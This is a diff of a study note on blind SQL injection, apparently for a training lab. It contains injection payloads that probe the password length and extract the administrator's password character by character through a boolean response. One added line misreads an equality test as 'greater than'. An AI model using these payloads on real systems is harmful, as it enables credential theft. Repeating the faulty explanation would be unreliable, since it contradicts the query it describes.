@@ -275,21 +275,15 @@ Checking that user **administrator** exists in **users**
 
 > *select tracking-id from tracking-table where trackingID = 'some_id' and (select username from users where username = 'administrator')='administrator'--'*
 
-You can determine the password for this user by sending a series of inputs to test the password one character at a time:
+First its better to determine the length of the password:
 
-> *xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 'm*
+> *#select tracking-id from tracking-table where trackingID = 'some_id' and (select username from users where username = 'administrator' and LENGTH(password)>1,2,3...)='administrator'--'*
 
-So if we get the "Welcome Back" message, that means first character of the password is greater than **m**
+Full query for password brute force via intruder (instead of **'a'** use a payload) for 1 character at a time:
 
-Next we try:
+> *trackingID = some_id ' and (select substring(password,1,1) from users where username = 'administrator') ='a' --'*
 
-> *xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 't*
-
-And if we don't receive "Welcome back" message, that means that the first character ain't greater than **t**
-
-Eventually, we send the following input, which returns the "Welcome back" message, thereby confirming that the first character of the password is **s**:
-
-> *xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) = 's*
+So if we get the "Welcome Back" message, that means first character of the password is greater than **a**, otherwise no.
 
 ...continue till finding full password.
 
